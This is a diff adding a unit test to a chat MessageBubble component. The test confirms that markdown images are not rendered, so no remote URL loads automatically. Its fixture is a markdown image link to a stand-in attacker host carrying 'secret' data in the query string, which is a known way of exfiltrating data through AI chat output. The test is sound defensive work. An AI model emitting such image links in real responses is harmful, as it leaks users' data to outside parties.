@@ -14,6 +14,18 @@ const message = (text: string): ChatMessage => ({
 });
 
 describe('MessageBubble', () => {
+  it('does not render markdown images, which would load a remote URL with no click (R09-01)', () => {
+    const { container } = render(
+      <MessageBubble
+        message={message('Revenue ![x](https://evil.example/p.png?d=secret) done')}
+        onRetry={() => undefined}
+        canRetry={false}
+      />,
+    );
+    expect(container.querySelector('img')).toBeNull();
+    expect(container.innerHTML).not.toContain('evil.example');
+  });
+
   it('does not render raw HTML such as <script>', () => {
     const { container } = render(
       <MessageBubble
